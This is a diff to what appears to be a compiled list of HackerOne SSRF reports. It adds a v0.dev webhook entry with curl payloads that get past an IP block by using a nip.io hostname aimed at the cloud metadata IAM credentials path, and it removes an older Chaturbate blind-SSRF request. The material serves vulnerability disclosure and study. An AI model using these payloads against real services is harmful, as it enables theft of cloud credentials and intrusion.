@@ -1095,6 +1095,42 @@ def apply(url: String): Fu[Option[RealPlayers]] = cache.get(url)
 ws.url(url).withRequestTimeout(3.seconds).get()
 ```
 
+## #3757841 POST /v1/hooks (api.v0.dev) — SSRF protection bypass via DNS rebinding allows outbound requests to cloud IMDS (GCP/AWS) — vercel — - — Server-Side Request Forgery (SSRF)
+Source: `hackerone/reports/2026/3757841.md` (https://hackerone.com/reports/3757841)
+
+```
+# Direct IP → correctly blocked
+curl -s -X POST "https://api.v0.dev/v1/hooks" \
+  -H "Authorization: Bearer YOUR_VCA_TOKEN" \
+  -H "Content-Type: application/json" \
+  -d '{"name":"test","url":"http://169.254.169.254/latest/meta-data/","events":["chat.created"]}'
+
+# Response:
+# {"error":{"type":"unprocessable_entity_error",
+#   "message":"Invalid webhook URL: Private, loopback, and link-local IP addresses are not allowed"}}
+```
+
+```
+curl -s -X POST "https://api.v0.dev/v1/hooks" \
+  -H "Authorization: Bearer YOUR_VCA_TOKEN" \
+  -H "Content-Type: application/json" \
+  -d '{
+    "name": "ssrf-nip",
+    "url": "http://169.254.169.254.nip.io/latest/meta-data/iam/security-credentials/",
+    "events": ["chat.created"]
+  }'
+```
+
+```
+{
+  "id": "6pX25ITXxOu",
+  "object": "hook",
+  "name": "ssrf-nip",
+  "events": ["chat.created"],
+  "url": "http://169.254.169.254.nip.io/latest/meta-data/iam/security-credentials/"
+}
+```
+
 ## #2932960 [my.stripo.email] Blind SSRF Vulnerability in Stripo App Export via Missing Endpoints Export Email Message to Zapier — stripo — - — Server-Side Request Forgery (SSRF)
 Source: `hackerone/reports/2025/2932960.md` (https://hackerone.com/reports/2932960)
 
@@ -1385,25 +1421,5 @@ Repository storage paths:
 - default:      /var/opt/gitlab/git-data/repositories
 GitLab Shell path:              /opt/gitlab/embedded/service/gitlab-shell
 Git:            /opt/gitlab/embedded/bin/git
-```
-
-## #411865 Blind SSRF at https://chaturbate.com/notifications/update_push/ — chaturbate — - — Server-Side Request Forgery (SSRF)
-Source: `hackerone/reports/2018/411865.md` (https://hackerone.com/reports/411865)
-
-```
-POST /notifications/update_push/ HTTP/1.1
-Host: chaturbate.com
-User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:62.0) Gecko/20100101 Firefox/62.0
-Accept: */*
-Accept-Language: en-US,en;q=0.5
-Referer: https://chaturbate.com/princesscin/
-Content-Type: application/x-www-form-urlencoded
-X-CSRFToken: YOURCSRFHERE
-X-Requested-With: XMLHttpRequest
-Content-Length: 408
-Cookie: YOURCOOKIEHERE
-Connection: close
-
-subscription={"endpoint":"http:\/\/███\/wpush\/v2\/████&unsub=false
 ```
 
